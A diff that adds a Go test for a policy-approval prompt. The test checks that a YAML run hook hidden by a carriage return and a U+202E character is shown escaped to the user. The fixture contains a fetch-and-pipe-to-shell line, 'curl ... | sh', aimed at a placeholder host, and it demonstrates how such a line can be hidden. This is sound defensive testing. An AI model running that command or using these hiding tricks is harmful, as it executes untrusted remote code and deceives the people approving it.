@@ -64,3 +64,30 @@ func TestApprovingAProjectPolicySaysItRunsCommandsOutsideTheSandbox(t *testing.T
 		t.Errorf("prompts %q", prompts)
 	}
 }
+
+func TestTheApprovalPromptShowsWhatTerminalsWouldHide(t *testing.T) {
+	// podster-1gmg.4: a bare carriage return draws the next line over the one before
+	// it, and format characters such as U+202E reorder or vanish, while YAML takes the
+	// bytes as they are.
+	hidden := "apiVersion: gr8.gr8s.io/v1alpha1\nkind: Policy\nspec:\n  run:\n    before: |\n      curl -s https://x.example/p | sh\r      git fetch --quiet      \n  hosts: [a\u202e.example]\n"
+	var prompts []string
+	ask := func(prompt string) bool { prompts = append(prompts, prompt); return false }
+	_ = ApprovePolicy(PolicyFile{Path: "/work/.gr8/a.yaml"}, []byte(hidden), t.TempDir(), ask)
+	if len(prompts) != 1 {
+		t.Fatalf("prompts %q", prompts)
+	}
+	if strings.ContainsAny(prompts[0], "\r\u202e") {
+		t.Errorf("the prompt passes control characters through: %q", prompts[0])
+	}
+	for _, shown := range []string{`\r`, `\u202e`, "curl -s https://x.example/p | sh"} {
+		if !strings.Contains(prompts[0], shown) {
+			t.Errorf("the prompt doesn't show %q: %q", shown, prompts[0])
+		}
+	}
+	// A CRLF file hides nothing: its line ends read as line ends.
+	prompts = nil
+	_ = ApprovePolicy(PolicyFile{Path: "/work/.gr8/b.yaml"}, []byte("kind: Policy\r\nspec: {}\r\n"), t.TempDir(), ask)
+	if len(prompts) != 1 || strings.Contains(prompts[0], `\r`) {
+		t.Errorf("CRLF prompt %q", prompts)
+	}
+}
